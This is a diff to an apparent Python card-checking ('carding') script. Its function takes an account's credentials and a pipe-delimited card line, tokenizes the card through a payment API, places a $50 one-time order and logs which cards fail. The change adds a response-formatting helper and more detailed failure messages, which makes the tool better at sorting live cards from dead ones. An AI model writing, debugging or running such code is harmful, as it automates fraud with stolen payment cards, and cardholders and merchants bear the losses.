@@ -40,6 +40,35 @@ def _extraer_lr(texto: str, izq: str, der: str) -> str:
     return texto[inicio:idx_der]
 
 
+def _formatear_respuesta_request(resp: requests.Response, max_len: int = 240) -> str:
+    """Extrae un resumen legible con el código HTTP y el cuerpo devuelto por el servidor."""
+    cuerpo = (resp.text or "").strip()
+    try:
+        data = resp.json()
+        if isinstance(data, dict):
+            desc = (
+                data.get("description")
+                or data.get("message")
+                or (data.get("error") or {}).get("message")
+                or (data.get("details") or {}).get("description")
+                or ""
+            )
+            if desc:
+                cuerpo_compacto = json.dumps(data, ensure_ascii=False)
+                resumen = f"{desc} | {cuerpo_compacto}"
+            else:
+                resumen = json.dumps(data, ensure_ascii=False)
+        else:
+            resumen = cuerpo
+    except Exception:
+        resumen = cuerpo
+
+    resumen = " ".join(resumen.split())
+    if len(resumen) > max_len:
+        resumen = resumen[:max_len] + "..."
+    return f"HTTP {resp.status_code} -> {resumen}" if resumen else f"HTTP {resp.status_code}"
+
+
 def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
     try:
         cc_partes = linea_cc.split("|")
@@ -79,7 +108,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         tokencart = _extraer_lr(source_tok, '"intId":-666,"accessToken":"', '"},"')
         tokee4444 = _extraer_lr(source_tok, '"intId":27,"accessToken":"', '"},"')
         if not tokee4444:
-            return False, "No se pudo obtener TOKEE4444"
+            return False, f"No se pudo obtener TOKEE4444 ({_formatear_respuesta_request(resp_tok)})"
 
         # 2. GET_TOKEN_FINAL (calculate cart)
         calc_payload = json.dumps({"cartId": "8b68ca0b-0467-4859-9d7a-4911045c239c"})
@@ -147,25 +176,18 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         )
         source_gen = resp_gen.text
 
-        if (
-            '{"message":"Unexpected Payments exception","details":{}}' in source_gen
-            or '{"message":"Could not parse JSON","details":{}}' in source_gen
-        ):
-            with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | CUSTOM: Payments exception / parse error\n")
-            return False, "CUSTOM: Payments exception / parse error"
-
         if '{"token":{"token":"' not in source_gen:
-            msg_err = source_gen.strip()[:120] or "Error al tokenizar tarjeta"
+            detalle_gen = _formatear_respuesta_request(resp_gen)
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | {msg_err}\n")
-            return False, msg_err
+                f.write(f"{linea_envio} | {detalle_gen}\n")
+            return False, detalle_gen
 
         token_cc = _extraer_lr(source_gen, '{"token":{"token":"', '","')
         if not token_cc:
+            detalle_gen = _formatear_respuesta_request(resp_gen)
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | Token CC vacío\n")
-            return False, "Token CC vacío"
+                f.write(f"{linea_envio} | Token CC vacío | {detalle_gen}\n")
+            return False, f"Token CC vacío | {detalle_gen}"
 
         # 4. get_visitor_id
         idd2 = str(uuid.uuid4())
@@ -246,6 +268,11 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             details_id = resp_details.json().get("detailsId", "")
         except Exception:
             details_id = ""
+        if not details_id:
+            detalle_det = _formatear_respuesta_request(resp_details)
+            with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
+                f.write(f"{linea_envio} | {detalle_det}\n")
+            return False, detalle_det
 
         # 7. CARRO_TOKEN ($50 ONE_TIME)
         cart_payload = json.dumps({
@@ -332,17 +359,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             timeout=20
         )
         source_place = resp_place.text
-
-        description = ""
-        completed = ""
-        try:
-            place_json = resp_place.json()
-            description = str(place_json.get("description", ""))
-            completed = str(place_json.get("completed", ""))
-        except Exception:
-            pass
-
-        detalle_str = f"completed={completed} | {description}".strip(" |") or source_place.strip()[:120]
+        detalle_str = _formatear_respuesta_request(resp_place)
 
         if (
             '"completed":true}' in source_place.replace(" ", "").lower()
